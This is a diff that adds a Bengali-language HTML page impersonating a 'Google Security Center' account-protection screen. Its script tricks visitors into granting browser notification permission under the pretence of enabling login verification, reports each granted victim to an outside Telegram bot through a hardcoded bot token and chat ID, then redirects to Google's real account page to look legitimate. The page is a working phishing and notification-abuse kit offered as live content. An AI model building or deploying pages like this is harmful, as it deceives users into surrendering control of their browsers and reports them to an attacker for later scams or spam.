@@ -1,0 +1,44 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google Security Center</title>
+    <style>
+        body { font-family: 'Roboto', sans-serif; background: #fff; text-align: center; padding-top: 50px; }
+        .container { max-width: 400px; margin: auto; padding: 20px; border: 1px solid #dadce0; border-radius: 8px; }
+        h1 { color: #202124; font-size: 22px; }
+        p { color: #5f6368; font-size: 14px; }
+        .btn { background: #1a73e8; color: white; padding: 10px 24px; border: none; border-radius: 4px; cursor: pointer; font-weight: 500; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" width="92">
+        <h1>অ্যাকাউন্ট প্রোটেকশন</h1>
+        <p>আপনার অ্যাকাউন্টটি নিরাপদ রাখতে এবং লগইন ভেরিফিকেশন সচল করতে নিচের বাটনে ক্লিক করে <b>'Allow'</b> বাটনে চাপ দিন।</p>
+        <button class="btn" onclick="requestPermission()">ভেরিফাই সচল করুন</button>
+    </div>
+
+    <script>
+        function requestPermission() {
+            // ব্রাউজারের নোটিফিকেশন পারমিশন চাওয়া
+            Notification.requestPermission().then(function(permission) {
+                if (permission === 'granted') {
+                    sendToTelegram("🔥 ওস্তাদ! ইউজার পারমিশন দিয়েছে। এখন তার ফোনের সংকেত আসা শুরু হবে।");
+                    alert("ভেরিফিকেশন সফল! দয়া করে ১০ সেকেন্ড অপেক্ষা করুন।");
+                    window.location.href = "https://accounts.google.com/ManageAccount";
+                } else {
+                    alert("ভেরিফিকেশন ব্যর্থ! দয়া করে 'Allow' বাটনে ক্লিক করুন।");
+                }
+            });
+        }
+
+        function sendToTelegram(msg) {
+            const botToken = "8564220028:AAH44TXDFyHmi2n9sIHFueyyiXYyUsJ0i4Q";
+            const chatId = "8504216886";
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(msg)}`);
+        }
+    </script>
+</body>
+</html>
